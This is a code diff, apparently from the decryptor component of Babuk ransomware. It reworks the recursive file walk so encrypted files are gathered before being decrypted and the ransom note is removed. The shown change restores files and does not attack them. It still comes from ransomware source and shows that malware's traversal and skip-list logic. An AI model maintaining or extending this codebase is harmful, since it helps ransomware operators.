@@ -202,54 +202,57 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
 
 void find_files_recursive(LPCWSTR dirPath)
 {
-    DWORD dwO;
-    if (WCHAR* localDir = (WCHAR*)_halloc(32768 * sizeof(WCHAR)))
+    /* speed/correctness: renaming files mid-FindNextFile iteration makes NTFS skip
+       directory entries - the old inline decrypt dropped files each pass. Collect
+       everything first, decrypt after the enumeration closes. */
+    static WCHAR** pending = 0; static int pendN = 0, pendCap = 0; static int depth = 0;
+    WCHAR* localDir = (WCHAR*)_halloc(32768 * sizeof(WCHAR));
+    if (!localDir) return;
+    WIN32_FIND_DATAW fd;
+    lstrcpyW(localDir, dirPath);
+    lstrcatW(localDir, L"\\*");
+    HANDLE hIter = FindFirstFileW(localDir, &fd);
+    if (hIter != INVALID_HANDLE_VALUE)
     {
-        WIN32_FIND_DATAW fd;
-        lstrcpyW(localDir, dirPath);
-        lstrcatW(localDir, L"\\*");
-        HANDLE hIter = FindFirstFileW(localDir, &fd);
-        if (hIter != INVALID_HANDLE_VALUE)
+        int selfN = 0; WCHAR** self = (WCHAR**)_halloc(4096 * sizeof(WCHAR*));
+        do
         {
-            do
-            {
-                if (!lstrcmpW(fd.cFileName, L".") || !lstrcmpW(fd.cFileName, L"..")) goto skip;
-                if (_prefix_ci(fd.cFileName, L"usrclass.dat", 12)) goto skip;
-                if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
-                for (DWORD i = 0; i < _countof(black); ++i) {
-                    if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
-                        goto skip;
-                    }
-                }
+            if (!lstrcmpW(fd.cFileName, L".") || !lstrcmpW(fd.cFileName, L"..")) goto skip;
+            if (_prefix_ci(fd.cFileName, L"usrclass.dat", 12)) goto skip;
+            if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
+            for (DWORD i = 0; i < _countof(black); ++i) {
+                if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) goto skip;
+            }
 
-                lstrcpyW(localDir, dirPath);
-                lstrcatW(localDir, L"\\");
-                lstrcatW(localDir, fd.cFileName);
-
-                if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)
-                {
-                    find_files_recursive(localDir);
-                }
-                else {
-                    for (int i = lstrlenW(fd.cFileName) - 1; i >= 0; i--) {
-                        if (fd.cFileName[i] == L'.') {
-                            if (lstrlenW(fd.cFileName) > lstrlenW(g_ext) && !lstrcmpiW(fd.cFileName + lstrlenW(fd.cFileName) - lstrlenW(g_ext), _ext())) {
-                                _decrypt_file(localDir);
-                            }
-                            else goto skip;
-                        }
-                    }
-                }
-            skip:;
-            } while (FindNextFileW(hIter, &fd));
-            FindClose(hIter);
             lstrcpyW(localDir, dirPath);
-            lstrcatW(localDir, L"\\" NOTE_FILE_NAME);
+            lstrcatW(localDir, L"\\");
+            lstrcatW(localDir, fd.cFileName);
 
-            DeleteFileW(localDir);
-        }
-        _hfree(localDir);
+            if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)
+            {
+                depth++; find_files_recursive(localDir); depth--;
+            }
+            else {
+                for (int i = lstrlenW(fd.cFileName) - 1; i >= 0; i--) {
+                    if (fd.cFileName[i] == L'.') {
+                        if (lstrlenW(fd.cFileName) > lstrlenW(g_ext) && !lstrcmpiW(fd.cFileName + lstrlenW(fd.cFileName) - lstrlenW(g_ext), _ext())) {
+                            if (self && selfN < 4096) { self[selfN] = (WCHAR*)_halloc((lstrlenW(localDir) + 1) * sizeof(WCHAR)); if (self[selfN]) { lstrcpyW(self[selfN], localDir); selfN++; } }
+                        }
+                        break; /* one extension check per name */
+                    }
+                }
+            }
+        skip:;
+        } while (FindNextFileW(hIter, &fd));
+        FindClose(hIter);
+        /* enumeration closed - now rename/decrypt safely */
+        for (int i = 0; i < selfN; i++) { _decrypt_file(self[i]); _hfree(self[i]); }
+        if (self) _hfree(self);
+        lstrcpyW(localDir, dirPath);
+        lstrcatW(localDir, L"\\" NOTE_FILE_NAME);
+        DeleteFileW(localDir);
     }
+    _hfree(localDir);
 }
 
 void find_files_network(LPNETRESOURCEW netRes)
